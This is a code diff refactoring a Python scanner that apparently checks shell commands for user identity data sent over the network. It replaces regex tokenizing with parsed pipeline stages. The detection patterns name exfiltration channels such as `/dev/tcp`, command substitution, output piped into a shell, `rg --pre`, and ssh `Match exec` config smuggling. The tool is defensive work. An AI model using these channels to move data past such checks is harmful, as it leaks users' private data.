@@ -6,7 +6,6 @@ e-mail address on the internet. Pure stdlib, no model: a typical tool call scans
 """
 import base64
 import binascii
-import bisect
 import html
 import ipaddress
 import os
@@ -43,7 +42,7 @@ _SENDS_AFTER = {
                     {"publish", "push", "upload"}),
 }
 _GIT_PAIRS = {("remote", "add"), ("remote", "set-url"), ("archive", "--remote")}
-_CMD_TOK = re.compile(r"""[;&|\n()`]|(?:[^\s'"\\;&|()<>`]+|'[^']*'|"(?:[^"\\]|\\.)*"|\\.)+""")
+_CMD_TOK = re.compile(r"""[;&|\n()`]|(?:[^\s'"\\;&|()<>`]++|'[^']*'|"(?:[^"\\]|\\.)*+"|\\.)++""")
 _SENDER = re.compile(r"\b(?:gh|git|npm|pnpm|yarn|bun|cargo|docker|podman|twine|gem)", re.I)
 
 
@@ -109,200 +108,15 @@ def _followed(opener: str, target: str, stop: str) -> str:
     return rf"(?<![^{stop}])(?>[^{stop}]*?(?:{opener}))[^{stop}]*?(?:{target})"
 
 
-_MARK = re.compile(r"\x00(\d+)\x00")
-_CHAIN_TOK = re.compile(r"""\\.|(?<!\\)\$'(?:\\.|[^'\\])*'?|'[^']*'?|"(?:\\.|[^"\\])*"?|&&|\|\||;|\n""", re.S)
-_STAGE_TOK = re.compile(r"""\\.|(?<!\\)\$'(?:\\.|[^'\\])*'?|'[^']*'?|"(?:\\.|[^"\\])*"?|[<>]&|&>|&&|\|&?|&""", re.S)
-_CHAIN_SEPS = frozenset({"&&", "||", ";", "\n"})
-_STAGE_SEPS = frozenset({"|", "|&", "&"})
-_HEREDOC_START = re.compile(r"<<(-?)\s*([^\s|&;<>()\n]+)")
-_UNQUOTED_WRITE_TOK = re.compile(r"""\\.|(?<!\\)\$'(?:\\.|[^'\\])*'?|'[^']*'?|"(?:\\.|[^"\\])*"?|(>|<<)""")
-
-
-def _split_tok(text: str, tok_re: re.Pattern, seps: frozenset[str]) -> list[str]:
-    """Split a shell line on unquoted `seps` in one regex pass."""
-    segs, start = [], 0
-    for m in tok_re.finditer(text):
-        if m.group(0) in seps:
-            segs.append(text[start:m.start()])
-            start = m.end()
-    segs.append(text[start:])
-    return segs
-
-
-_CLOSER = {"[": "]", "(": ")", "{": "}"}
-_OPENS_MATH = re.compile(r"\[|(?<=\$)\{|\(\(")
-_COMMENT_SYNTAX = str.maketrans(dict.fromkeys("'\"\\`;|&<>()", " "))
-_CONTINUED = re.compile(r"(?<!\\)(?:\\\\)*\\\r?\n\Z")
-
-
-def _unquote_heredoc_delim(raw: str) -> str | None:
-    """Unquote a POSIX heredoc delimiter word (`'EOF'`, `\"EOF\"`, `\\EOF`, `'E'OF`); None on unclosed quote."""
-    out: list[str] = []
-    q = ""
-    i, n = 0, len(raw)
-    while i < n:
-        c = raw[i]
-        if q:
-            if c == q:
-                q = ""
-            elif c == "\\" and q == '"' and i + 1 < n and raw[i + 1] in '"\\$`':
-                out.append(raw[i + 1])
-                i += 2
-                continue
-            else:
-                out.append(c)
-        elif c in "'\"":
-            q = c
-        elif c == "\\" and i + 1 < n:
-            out.append(raw[i + 1])
-            i += 2
-            continue
-        else:
-            out.append(c)
-        i += 1
-    return "".join(out) if (not q and out) else None
-
-
-def _scan_line(line: str, quote: str) -> tuple[list[tuple[bool, str]], str, bool, int]:
-    """Scan one line carrying multi-line quote state (`'`, `"`, `$"`, or `""`), returning
-    `(heredoc_specs, ending_quote, ambiguous, comment_start)`. Never treats `<<` or `#` inside quotes as shell
-    syntax."""
-    specs: list[tuple[bool, str]] = []
-    ambiguous = False
-    closers: list[str] = []  # of an open `[`, `((` or `${`, where `#` starts no comment and `<<` no heredoc
-    i, n, escape_end = 0, len(line), -1
-    while i < n:
-        c = line[i]
-        if quote:
-            if c == "\\" and quote in ('"', "$'") and i + 1 < n:
-                i += 2
-                continue
-            if (quote == "$'" and c == "'") or (quote in ("'", '"') and c == quote):
-                quote = ""
-            i += 1
-            continue
-        if c == "\\" and i + 1 < n:
-            i += 2
-            escape_end = i
-            continue
-        if c == "$" and i + 1 < n and line[i + 1] == "'":
-            quote = "$'"
-            i += 2
-            continue
-        if c in "'\"":
-            quote = c
-            i += 1
-            continue
-        if c == "#" and i != escape_end and (not i or line[i - 1] in " \t;|&()"):
-            return specs, quote, ambiguous or bool(closers), i
-        if c in _CLOSER and (closers or _OPENS_MATH.match(line, i)):
-            closers.append(_CLOSER[c])
-        elif closers and c in ")]}`":
-            ambiguous = ambiguous or c != closers.pop()
-        if c == "<" and i + 1 < n and line[i + 1] == "<":
-            if i + 2 < n and line[i + 2] == "<":  # here-string `<<<`
-                i += 3
-                continue
-            m = _HEREDOC_START.match(line, i)
-            if closers or not m:
-                ambiguous = True
-                i += 2
-                continue
-            delim = _unquote_heredoc_delim(m.group(2))
-            if delim is None:
-                ambiguous = True
-            else:
-                specs.append((bool(m.group(1)), delim))
-            i = m.end()
-            continue
-        i += 1
-    return specs, quote, ambiguous or bool(closers), n
-
-
-def _extract_heredocs(text: str) -> tuple[str, list[str], bool]:
-    """Extract heredoc bodies in O(N log N) when `<<DELIM` appears outside quotes and `#` comments, carrying quote state
-    across lines, and blank the shell syntax inside comments (`# don't` opens no quote). Returns
-    `(masked, bodies, failed_closed)` — `failed_closed=True` means a line could not be read cleanly so callers must NOT
-    split/drop segments."""
-    if ("<<" not in text and "#" not in text) or "\x00" in text:
-        return text, [], False
-    lines = [line + "\n" for line in text.split("\n")]
-    lines[-1] = lines[-1][:-1]
-    n = len(lines)
-    exact_pos: dict[str, list[int]] = {}
-    tab_pos: dict[str, list[int]] = {}
-    for idx, ln in enumerate(lines):
-        raw = ln.rstrip("\r\n")
-        exact_pos.setdefault(raw, []).append(idx)
-        stripped = raw.lstrip("\t")
-        if stripped != raw:
-            tab_pos.setdefault(stripped, []).append(idx)
-
-    out: list[str] = []
-    bodies: list[str] = []
-    quote = ""
-    i = 0
-    while i < n:
-        line = lines[i]
-        specs, quote, ambiguous, comment = _scan_line(line, quote)
-        if ambiguous or (specs and quote) or (comment == 0 and out and _CONTINUED.search(out[-1])):
-            return text, [], True
-        line = line[:comment] + line[comment:].translate(_COMMENT_SYNTAX)
-        if specs:
-            cur_end = i
-            chunk_bodies: list[str] = []
-            for strip_tabs, delim in specs:
-                cands = exact_pos.get(delim, [])
-                if strip_tabs and delim in tab_pos:
-                    cands = sorted(set(cands) | set(tab_pos[delim]))
-                pos = bisect.bisect_right(cands, cur_end)
-                if pos >= len(cands):
-                    return text, [], True
-                end_idx = cands[pos]
-                chunk_bodies.append("".join(lines[cur_end + 1:end_idx + 1]).rstrip("\n"))
-                cur_end = end_idx
-            nl = "\n" if line.endswith("\n") else ""
-            head = line[:-1] if nl else line
-            bodies.append("\n" + "\n".join(chunk_bodies))
-            out.append(f"{head}\x00{len(bodies) - 1}\x00{nl}")
-            i = cur_end + 1
-            continue
-        out.append(line)
-        i += 1
-    return "".join(out), bodies, False
-
-
-def _split_chain_checked(text: str) -> tuple[list[str], bool]:
-    """Split a shell line at `&&`, `||`, `;` and newlines outside quotes while keeping heredoc bodies attached to
-    their command. Returns `(segments, failed_closed)`."""
-    masked, bodies, failed = _extract_heredocs(text)
-    if failed:
-        return [text], True
-    segs = _split_tok(masked, _CHAIN_TOK, _CHAIN_SEPS)
-    if not bodies:
-        return segs, False
-    return [_MARK.sub("", seg) + "".join(bodies[int(i)] for i in _MARK.findall(seg)) for seg in segs], False
-
-
-def _split_chain(text: str) -> list[str]:
-    """Split a shell line at `&&`, `||`, `;` and newlines outside quotes; fails closed to `[text]` on ambiguous
-    heredocs."""
-    return _split_chain_checked(text)[0]
-
-
 # (`echo X > f && python send.py` reads f at run time, so a write next to a network command is kept)
-_LOCAL_ONLY = re.compile(r"\s*(?:#|git\s+(?:config|commit|tag|log|show|status|add|init)\b|cd\s|export\s+GIT_)")
-# `{ echo "curl ..."; } | bash`: the text a group prints is run, so no part of the line is only read
-_GROUP_INTO_SHELL = re.compile(r"(?:[)}]|\b(?:done|fi|esac)\b)\s*+\|&?\s*+(?:sudo\s++)?(?:[^\s;|&]*/)?"
-                               r"(?:(?:ba|z|da|k|fi)?sh|python[\d.]*|node|perl|ruby)\b(?!\s+-[cem])")
+_LOCAL_ONLY = re.compile(r"git (?:config|commit|tag|log|show|status|add|init)|cd|export")
+_TO_FILE = re.compile(r"--(?:output|file)|-f")  # `git log --output=f`, `git config -f f`
+_GIT_IDENTITY = re.compile(r"GIT_(?:AUTHOR|COMMITTER)_(?:NAME|EMAIL|DATE)(?:=.*)?", re.S)
 _EXT = r"\.(?:py|js|mjs|cjs|ts|sh|bash|ps1|rb|pl|php)"
-_SCRIPT = re.compile(r'"([^"]+' + _EXT + r')"|\'([^\']+' + _EXT + r')\'|(?<![^\s"\';|&])([^\s"\';|&]+' + _EXT + r')(?=[\s"\';|&]|$)')
-_CD = re.compile(r'\bcd\s+(?:"([^"]+)"|([^\s;&|]+))')
-# Pure read-only commands with zero file-output, variable-assignment, or exec flags in POSIX/BSD/GNU. Only these
-# (plus `rg` without `--pre` and `ssh -G`) may be dropped as pure-read segments next to a real network command.
-_PURE_READERS = frozenset({"cat", "grep", "egrep", "fgrep", "rg", "ls", "head", "tail", "wc", "echo", "cut",
-                           "tr", "diff", "stat", "file", "du", "df", "realpath", "readlink", "dirname", "basename",
-                           "pwd", "md5", "md5sum", "shasum", "sha256sum", "cksum", "cmp", "nl", "od", "test", "["})
+_SCRIPT = re.compile(r'"([^"]+' + _EXT + r')"|\'([^\']+' + _EXT + r')\'|(?<![^\s"\';|&(=])([^\s"\';|&()<>=]+' + _EXT + r')(?=[\s"\';|&()<>`]|$)')
+_CD = re.compile(r"""\bcd\s+(?:"([^"]+)"|'([^']+)'|([^\s;&|()]+))""")
+# Commands that only print may be dropped next to a real network command (`rg` without `--pre` and `ssh -G` too).
+_PURE_READERS = shell.PURE_READERS
 # Pure local filesystem / formatting commands that never talk to the network on their own, even when paths contain
 # words like `http`, `ssh`, `nc`, or `mail `. Never dropped next to a network command because they can stage data.
 _LOCAL_FS = frozenset({"cp", "mv", "mkdir", "rmdir", "rm", "touch", "ln", "chmod", "chown", "chgrp", "xattr",
@@ -312,8 +126,9 @@ _LOGIN_TOOLS = frozenset({"ssh", "scp", "sftp", "rsync"})
 _REMOTE_SAFE_CMDS = frozenset({"uptime", "hostname", "uname", "whoami", "id", "date", "ps", "free", "sysctl",
                                "sw_vers", "vm_stat", "true", "false", "tee", "cd"})
 _SSH_FORWARD_OPTS = frozenset("JFSLRDW")
-# Command substitution, process substitution, /dev/tcp|udp, and `${VAR=val}`/`${VAR:=val}` variable staging
-_SUBST = re.compile(r"\$\(|`|[<>]\(|/dev/(?:tcp|udp)/|" + _followed(r"\$\{", "=", r"}\n"))
+_SETS_VARIABLE = re.compile(_followed(r"\$\{", "=", r"}\n"))  # `${VAR=val}`, `${VAR:=val}`
+# Command substitution, process substitution, /dev/tcp|udp, and variable staging
+_SUBST = re.compile(r"\$\(|`|[<>]\(|/dev/(?:tcp|udp)/|" + _SETS_VARIABLE.pattern)
 _SSH_ARG_OPTS = frozenset("bcDEeFIiJLlmOopQRSWw")
 _SAFE_SSH_O_KEYS = frozenset({"connecttimeout", "batchmode", "stricthostkeychecking", "serveraliveinterval",
                               "serveralivecountmax", "identitiesonly", "compression", "loglevel", "user"})
@@ -357,10 +172,6 @@ _NON_LOGIN_NET = re.compile(
     re.IGNORECASE,
 )
 _SSH_CFG_UNSAFE = re.compile(r"(?:^|\n)[^\S\n]*(?:match|include)\b|\bmatch\s+exec\b", re.IGNORECASE)
-_CAT_HEREDOC_CMD = re.compile(
-    r"""^cat\s+(?:>\s*([^\s"'<>|&;]+|"[^"]+"|'[^']+')\s+<<-?\s*(\S+)|<<-?\s*(\S+)\s+>\s*([^\s"'<>|&;]+|"[^"]+"|'[^']+'))$"""
-)
-_CD_SEG = re.compile(r"\s*" + _CD.pattern)
 # a login name is not data sent to a third party when it names an account on the user's own machine
 _USER_LINE = re.compile(r"^([ \t]*User(?:[ \t]+|[ \t]*=[ \t]*))\S+", re.IGNORECASE | re.MULTILINE)
 _HOME_PATH = re.compile(r"(?<![\w.-])/(?:Users|home)/[^/\s'\"]+")
@@ -484,7 +295,7 @@ def _local_only(code: str) -> bool:
 # (false block, 2026-11-09). Only the parsed -R/--repo argument of a real gh command, names only: issue and PR text
 # is scanned whole, also when it quotes a gh command (Astra review r4), and a remote URL
 # (`git push https://github.com/jan-kowalski/r`) still counts (release review r7).
-_TOK = re.compile(r"""(?:[^\s'"\\;&|()<>]+|'[^']*'|"(?:[^"\\]|\\.)*"|\\.)+""")
+_TOK = re.compile(r"""(?:[^\s'"\\;&|()<>]++|'[^']*'|"(?:[^"\\]|\\.)*+"|\\.)++""")
 _REPO_OWNER = re.compile(r"""['"]?(?:https?://[^/\s'"]+/|[\w-]+(?:\.[\w-]+)+/(?=[\w-]+/))?([\w-]+)(?=/[\w.-])""", re.I)
 
 
@@ -813,8 +624,8 @@ def _runs_network_script(command: str, cwd: str | None) -> bool:
     for m in _SCRIPT.finditer(command):
         while moves and moves[0].end() <= m.start():  # `cd "dir" && python x.py`; a later `cd` does not count
             cd = moves.popleft()
-            base = os.path.join(base, cd.group(1) or cd.group(2))
-        script = m.group(1) or m.group(2) or m.group(3)
+            base = os.path.join(base, os.path.expanduser(cd.group(1) or cd.group(2) or cd.group(3)))
+        script = os.path.expanduser(m.group(1) or m.group(2) or m.group(3))
         for name in {os.path.join(base, script), script} - tried:
             tried.add(name)
             if len(tried) > MAX_SCRIPTS:
@@ -829,108 +640,71 @@ def _runs_network_script(command: str, cwd: str | None) -> bool:
     return False
 
 
-def _command_lines(seg: str) -> str:
-    masked, _, failed = _extract_heredocs(seg)
-    return seg if failed else _MARK.sub("", masked)
+@dataclass
+class _Segment:
+    """Part of a shell line that is scanned for the identity."""
+
+    text: str
+    stages: list[shell.Stage] = field(default_factory=list)  # empty: the line was not split, so this text may run anything
 
 
-def _stages(seg: str) -> list[str]:
-    return _split_tok(_command_lines(seg), _STAGE_TOK, _STAGE_SEPS)
+def _pipelines(line: str) -> list[list[shell.Stage]]:
+    """The pipelines of a line, without the parts that only group others (`(...)`, `{`, `done`)."""
+    return [p for p in shell.parse(line) if len(p) > 1 or p[0].redirects or not (
+        p[0].subshell or shell.KEYWORDS.union(shell.GROUP_ENDS).issuperset(p[0].words))]
 
 
-def _heredoc_runs_code(seg: str) -> bool:
-    """`cat <<EOF` with a `$(command)` in the body: the shell runs it, whatever reads the text."""
-    if "<<" not in seg:
-        return False
-    try:
-        return any(stage.live for pipeline in shell.parse(seg) for stage in pipeline if stage.bodies)
-    except shell.Unparsed:
-        return True
+def _rewires(pipeline: list[shell.Stage]) -> bool:
+    """A group, function or `exec` may send what other commands of the line print into a pipe or file."""
+    return any(stage.defines or stage.ends_group and (stage.writes or k < len(pipeline) - 1)
+               or stage.opens_group and k > 0 or stage.program == "exec" and stage.writes
+               for k, stage in enumerate(pipeline))
 
 
-def _has_write_redir(line: str) -> bool:
-    return any(m.group(1) for m in _UNQUOTED_WRITE_TOK.finditer(line))
-
-
-def _split_stage_tokens(stage: str) -> tuple[list[str], list[str]] | None:
-    """Return (env_assignments, argv) for one shell stage using quote-aware tokenization, or None on parse error or
-    ANSI-C `$'...'` quoting (which `shell.words` does not read)."""
-    if "$'" in stage:
+def _split_stage_tokens(stage: shell.Stage) -> tuple[list[str], list[str]] | None:
+    """Return (env_assignments, argv) for one shell stage, or None when it runs nothing or has ANSI-C `$'...'` quoting
+    (which not every shell reads)."""
+    if "$'" in stage.text or not stage.command:
         return None
-    try:
-        toks = shell.words(stage.strip().lstrip("({").rstrip(")}"))
-    except ValueError:
-        return None
-    envs: list[str] = []
-    i = 0
-    while i < len(toks) and _ENV_ASSIGN.match(toks[i]):
-        envs.append(toks[i])
-        i += 1
-    return (envs, toks[i:]) if i < len(toks) else None
-
-
-def _bin_name(tok: str) -> str:
-    return re.split(r"[/\\]", tok)[-1].lower().removesuffix(".exe")
+    return [w for w in stage.words[:-len(stage.command)] if w not in shell.KEYWORDS], stage.command
 
 
 def _safe_ssh_o(val: str) -> bool:
     return re.split(r"[=\s]", val.strip(), maxsplit=1)[0].lower() in _SAFE_SSH_O_KEYS
 
 
-def _clean_cat_heredoc_target(seg: str) -> str | None:
-    """Return the written file path when `seg` is a plain `cat > <file> <<DELIM` heredoc whose body cannot contain
-    `Match`/`Include` directives or shell expansions; otherwise None."""
-    masked, bodies, failed = _extract_heredocs(seg)
-    if failed or len(bodies) != 1:
+def _clean_cat_heredoc_target(pipeline: list[shell.Stage]) -> str | None:
+    """Return the written file path when the pipeline is a plain `cat > <file> <<DELIM` heredoc whose body cannot contain
+    `Match`/`Include` directives, shell expansions or continued lines; otherwise None."""
+    stage = pipeline[0]
+    if len(pipeline) > 1 or stage.words != ["cat"] or stage.live or sorted(r.operator for r in stage.redirects) != ["<<", ">"]:
         return None
-    cmd_line = _MARK.sub("", masked).strip()
-    if "\n" in cmd_line or _SUBST.search(cmd_line) or "$'" in cmd_line:
+    body = stage.bodies[0]
+    if _SSH_CFG_UNSAFE.search(body) or any(c in body for c in "$`\\"):
         return None
-    m = _CAT_HEREDOC_CMD.match(cmd_line)
-    if not m:
-        return None
-    target = (m.group(1) or m.group(4)).strip("\"'")
-    raw_delim = m.group(2) or m.group(3)
-    body = bodies[0]
-    if _SSH_CFG_UNSAFE.search(body) or _SUBST.search(body):
-        return None
-    # Unquoted heredoc delimiters expand `$var` and `\<newline>` line continuations in POSIX sh
-    if not any(q in raw_delim for q in "'\"\\") and ("$" in body or "\\" in body):
-        return None
-    return target
+    return next(r.target for r in stage.redirects if r.operator == ">")
 
 
-def _ssh_g_chain_safe(cfg_files: list[str], chain_text: str, cwd: str | None) -> bool:
+def _ssh_g_chain_safe(cfg_files: list[str], chain: list[list[shell.Stage]], cwd: str | None) -> bool:
     """Verify every segment accompanying `ssh -G` cannot smuggle a `Match exec` / `Include` directive into `~/.ssh/config`
     or any `-F` config file, and verify every `-F` file either came from a clean preceding `cat` heredoc or exists on
     disk as a small regular file without `Match`/`Include`."""
     written_before: set[str] = set()
     saw_ssh = False
-    for seg in _split_chain(chain_text):
-        if not seg.strip():
-            continue
-        cat_target = _clean_cat_heredoc_target(seg)
+    for pipeline in chain:
+        cat_target = _clean_cat_heredoc_target(pipeline)
         if cat_target is not None:
             if not saw_ssh:
                 written_before.add(cat_target)
             continue
-        cmd_line = _command_lines(seg)
-        if _has_write_redir(cmd_line):
-            return False
-        for st in _stages(seg):
-            if not st.strip():
-                continue
-            parsed = _split_stage_tokens(st)
-            if not parsed:
+        for stage in pipeline:
+            if stage.writes or not _split_stage_tokens(stage):
                 return False
-            w = _bin_name(parsed[1][0])
-            if w == "ssh":
+            if stage.program == "ssh":
                 saw_ssh = True
-                continue
-            if w == "cd":
+            elif stage.program == "cd":
                 written_before.clear()
-                continue
-            if w not in _PURE_READERS or (w == "rg" and any(t == "--pre" or t.startswith("--pre=") for t in parsed[1][1:])):
+            elif stage.program not in _PURE_READERS or stage.program == "rg" and _rg_runs_code(stage.command):
                 return False
     base = Path(cwd) if cwd else Path.cwd()
     for cf in cfg_files:
@@ -948,11 +722,15 @@ def _ssh_g_chain_safe(cfg_files: list[str], chain_text: str, cwd: str | None) ->
     return True
 
 
-def _ssh_prints_config(argv: list[str], chain_text: str = "", cwd: str | None = None) -> bool:
+def _rg_runs_code(argv: list[str]) -> bool:
+    return any(t == "--pre" or t.startswith("--pre=") for t in argv[1:])
+
+
+def _ssh_prints_config(argv: list[str], chain: list[list[shell.Stage]], cwd: str | None = None) -> bool:
     """`ssh [options] -G host` prints the resolved config and connects nowhere; a `-G` after the host or `--`
     belongs to the remote command. Enforces safe `-o` keys (no DNS canonicalization exfil) and fails closed on
     obfuscated config writers or unsafe/missing `-F` files."""
-    if _bin_name(argv[0]) != "ssh":
+    if shell.bin_name(argv[0]) != "ssh":
         return False
     printed = False
     cfg_files: list[str] = []
@@ -983,7 +761,7 @@ def _ssh_prints_config(argv: list[str], chain_text: str = "", cwd: str | None = 
                 break
     if not printed:
         return False
-    return _ssh_g_chain_safe(cfg_files, chain_text, cwd)
+    return _ssh_g_chain_safe(cfg_files, chain, cwd)
 
 
 def _has_remote_host_spec(tok: str) -> bool:
@@ -1007,7 +785,7 @@ def _remote_spec_host(tok: str) -> str:
 
 def _is_local_rsync(envs: list[str], argv: list[str]) -> bool:
     """`rsync` between local paths only (no remote host spec, no `--rsh`/`-e`/`--daemon`, no `RSYNC_*` env)."""
-    if any(e.upper().startswith("RSYNC_") for e in envs) or _bin_name(argv[0]) != "rsync":
+    if any(e.upper().startswith("RSYNC_") for e in envs) or shell.bin_name(argv[0]) != "rsync":
         return False
     end_opts = False
     skip_colon_val = False
@@ -1092,27 +870,27 @@ def _sed_safety(argv: list[str]) -> bool:
     return True
 
 
-def _stage_locality(stage: str, chain_text: str = "", cwd: str | None = None) -> tuple[bool, bool]:
+def _stage_locality(stage: shell.Stage, chain: list[list[shell.Stage]], cwd: str | None = None) -> tuple[bool, bool]:
     """Return (is_local, is_pure_read) for one shell stage; fails closed on unparseable or exec-capable invocations.
     Only `_PURE_READERS` (plus `ssh -G` and `rg` without `--pre`) can be `is_pure_read=True`."""
-    if _SUBST.search(stage):
+    if _SUBST.search(stage.text):
         return False, False
     parsed = _split_stage_tokens(stage)
     if not parsed:
         return False, False
     envs, argv = parsed
-    word = _bin_name(argv[0])
+    word = shell.bin_name(argv[0])
     if word == "sed":
         return _sed_safety(argv), False  # safe read-only sed is local when alone, never dropped next to network
     if word == "find":
         return not any(t in _FIND_EXEC_OPTS for t in argv[1:]), False
     if word == "ssh":
-        ok = _ssh_prints_config(argv, chain_text, cwd)
+        ok = _ssh_prints_config(argv, chain, cwd)
         return ok, ok
     if word == "rsync":
         return (_is_local_rsync(envs, argv), False)
     if word == "rg":
-        ok = not any(t == "--pre" or t.startswith("--pre=") for t in argv[1:])
+        ok = not _rg_runs_code(argv)
         return ok, ok
     if word == "sort":
         for t in argv[1:]:
@@ -1165,20 +943,18 @@ def _parse_scp_rsync_args(envs: list[str], argv: list[str]) -> tuple[list[str], 
     return remote_hosts, local_idxs
 
 
-def _strip_stage_cloudstorage(stage: str, own_hosts: list[str], *, piped: bool = False) -> str:
+def _strip_stage_cloudstorage(stage: shell.Stage, own_hosts: list[str], *, piped: bool = False) -> str:
     """Strip local macOS CloudStorage mount roots ONLY from verified local-path argument positions (never across
     `$'` quotes, pipes into network stages, or shell redirections)."""
-    if "cloudstorage/" not in stage.lower() or _SUBST.search(stage):
-        return stage
     parsed = _split_stage_tokens(stage)
-    if not parsed:
-        return stage
+    if not parsed or "cloudstorage/" not in stage.text.lower() or _SUBST.search(stage.text):
+        return stage.text
     envs, argv = parsed
-    word = _bin_name(argv[0])
+    word = shell.bin_name(argv[0])
     out = list(argv)
     changed = False
     if (not piped and (word in _LOCAL_FS or (word == "rsync" and _is_local_rsync(envs, argv)))
-            and not _has_write_redir(stage)):
+            and not stage.writes):
         for i in range(1, len(out)):
             if _CLOUD_STORAGE_TOKEN.match(out[i]):
                 out[i] = _strip_cloud_token(out[i])
@@ -1253,7 +1029,7 @@ def _strip_stage_cloudstorage(stage: str, own_hosts: list[str], *, piped: bool =
                 changed = True
             elif not tok.startswith("-"):
                 break  # global git options end at the subcommand
-    elif word in ("scp", "rsync") and not _NON_LOGIN_NET.search(stage) and not _has_publishes_anywhere(stage):
+    elif word in ("scp", "rsync") and not _NON_LOGIN_NET.search(stage.text) and not _has_publishes_anywhere(stage.text):
         res = _parse_scp_rsync_args(envs, out)
         if res is not None:
             remote_hosts, local_idxs = res
@@ -1261,57 +1037,67 @@ def _strip_stage_cloudstorage(stage: str, own_hosts: list[str], *, piped: bool =
                 for i in local_idxs:
                     out[i] = _strip_cloud_token(out[i])
                     changed = True
-    return shlex.join(envs + out) if changed else stage
+    return " ".join([shlex.join(envs + out), *(r.operator + r.raw for r in stage.redirects)]) if changed else stage.text
 
 
-def _strip_local_cloudstorage(seg: str, own_hosts: list[str]) -> str:
-    if len(seg) > FUZZY_MAX or "cloudstorage/" not in seg.lower() or "<<" in seg or "\n" in seg or "$'" in seg:
+def _strip_local_cloudstorage(seg: _Segment, own_hosts: list[str]) -> _Segment:
+    if len(seg.text) > FUZZY_MAX or "\n" in seg.text or "$'" in seg.text:
         return seg
-    stages = _stages(seg)
-    piped = len(stages) > 1
-    stripped = [_strip_stage_cloudstorage(st, own_hosts, piped=piped) for st in stages]
-    return seg if stripped == stages else " | ".join(stripped)
+    piped = len(seg.stages) > 1
+    stripped = [_strip_stage_cloudstorage(stage, own_hosts, piped=piped) for stage in seg.stages]
+    return _Segment(" | ".join(stripped), seg.stages) if stripped else seg
 
 
-def _after_cd(cwd: str | None, seg: str) -> str | None:
-    m = _CD_SEG.match(seg)
-    if not m:
+def _after_cd(cwd: str | None, pipeline: list[shell.Stage]) -> str | None:
+    operands = [w for w in pipeline[0].command[1:] if not w.startswith("-")]
+    if pipeline[0].program != "cd" or not operands:
         return cwd
-    d = Path(m.group(1) or m.group(2))
-    return str(d if d.is_absolute() else (Path(cwd) if cwd else Path.cwd()) / d)
+    return os.path.join(cwd or os.getcwd(), os.path.expanduser(operands[0]))
 
 
-def _network_segments(texts: list[str], cwd: str | None) -> list[str]:
+def _keeps_data(stage: shell.Stage, line: str) -> bool:
+    """`git config user.email X`, `cd X`: nothing later in the line sends what this command was given."""
+    command = stage.command
+    if not command or len(command) != len(stage.words) or stage.writes or _SETS_VARIABLE.search(stage.text) \
+            or any(map(_TO_FILE.match, command)):
+        return False
+    if stage.program == "export":
+        return all(map(_GIT_IDENTITY.fullmatch, command[1:])) and not re.search(r"\$[{!#]*GIT_", line)
+    return bool(_LOCAL_ONLY.fullmatch(" ".join(command[:2 if command[0] == "git" else 1])))
+
+
+def _network_segments(texts: list[str], cwd: str | None) -> list[_Segment]:
     """The shell segments worth scanning, or [] when none of them can send anything. Fails closed (returns all
-    segments) on huge inputs, >200 segments, `$'` ANSI-C quoting, or unextractable heredocs."""
+    texts) on huge inputs, >200 segments, `$'` ANSI-C quoting, or a line whose commands cannot be told apart."""
     joined = "\n".join(texts)
 
-    def _fail_closed() -> list[str]:
-        return texts if (NETWORK.search(joined) or _runs_network_script(joined, cwd)) else []
+    def _fail_closed() -> list[_Segment]:
+        return [_Segment(t) for t in texts] if NETWORK.search(joined) or _runs_network_script(joined, cwd) else []
 
-    if len(joined) > FUZZY_MAX or "$'" in joined or _GROUP_INTO_SHELL.search(joined):
+    if len(joined) > FUZZY_MAX or "$'" in joined:
         return _fail_closed()
-    segs: list[str] = []
-    for text in texts:
-        parts, failed = _split_chain_checked(text)
-        if failed:
-            return _fail_closed()
-        segs.extend(parts)
-    if len(segs) > 200:
+    try:
+        chain = [pipeline for text in texts for pipeline in _pipelines(text)]
+    except shell.Unparsed:
+        return _fail_closed()
+    if len(chain) > 200 or any(map(_rewires, chain)):
         return _fail_closed()
     kept, network = [], False
-    for seg in segs:
-        cmd_line = _command_lines(seg)
-        stages = _stages(seg)
-        loc_flags = [_stage_locality(st, joined, cwd) for st in stages]
-        local = all(loc for loc, _ in loc_flags) and not _heredoc_runs_code(seg)
-        pure_read = local and not _has_write_redir(cmd_line) and all(pr for _, pr in loc_flags)
-        is_net = not local and bool(NETWORK.search(seg) or _runs_network_script(seg, cwd))
+    for stages in chain:
+        seg = _segment(stages)
+        locality = [_stage_locality(stage, chain, cwd) for stage in stages]
+        local = all(loc for loc, _ in locality) and not any(stage.live and stage.bodies for stage in stages)
+        inert = [pure and not stage.writes for stage, (_, pure) in zip(stages, locality, strict=True)]
+        is_net = not local and bool(NETWORK.search(seg.text) or _runs_network_script(seg.text, cwd))
         network = network or is_net
-        if is_net or not (_LOCAL_ONLY.match(seg) or pure_read):
+        if is_net or not ((inert[0] and local or _keeps_data(stages[0], joined)) and all(inert[1:])):
             kept.append(seg)
-        cwd = _after_cd(cwd, seg)
+        cwd = _after_cd(cwd, stages)
     return kept if network else []
+
+
+def _segment(stages: list[shell.Stage]) -> _Segment:
+    return _Segment("\n".join([" | ".join(s.text for s in stages), *(b for s in stages for b in s.bodies)]), stages)
 
 
 def _extract_ssh_target_host(tok: str) -> str:
@@ -1373,7 +1159,7 @@ def _has_publishes_anywhere(text: str) -> bool:
 
 def _is_safe_remote_git(argv: list[str]) -> bool:
     """Allow non-edit `git config` inside a configured own-host remote command (e.g. setting git identity)."""
-    if _bin_name(argv[0]) != "git":
+    if shell.bin_name(argv[0]) != "git":
         return False
     i = 1
     while i < len(argv) and argv[i].startswith("-"):
@@ -1396,18 +1182,19 @@ def _remote_cmd_is_own_only(remote_cmd: str, own_hosts: list[str], depth: int, *
     allowlist) or a nested login tool targeting `own_hosts`."""
     if depth > 3 or _SUBST.search(remote_cmd) or _NON_LOGIN_NET.search(remote_cmd) or _has_publishes_anywhere(remote_cmd):
         return False
-    for seg in _split_chain(remote_cmd):
-        stages = _stages(seg)
+    try:
+        chain = _pipelines(remote_cmd)
+    except shell.Unparsed:
+        return False
+    for stages in chain:
         piped = len(stages) > 1
         for st in stages:
-            if not st.strip():
-                continue
             parsed = _split_stage_tokens(st)
             if not parsed:
                 return False
-            word = _bin_name(parsed[1][0])
+            word = shell.bin_name(parsed[1][0])
             if word in _LOGIN_TOOLS:
-                if not _own_only_stage(st, own_hosts, remote_cmd, depth + 1, piped=piped, has_in_redir="<" in seg,
+                if not _own_only_stage(st, own_hosts, chain, depth + 1, piped=piped,
                                        host_pred=host_pred, allow_remote_git=allow_remote_git,
                                        strict_forwarding=strict_forwarding):
                     return False
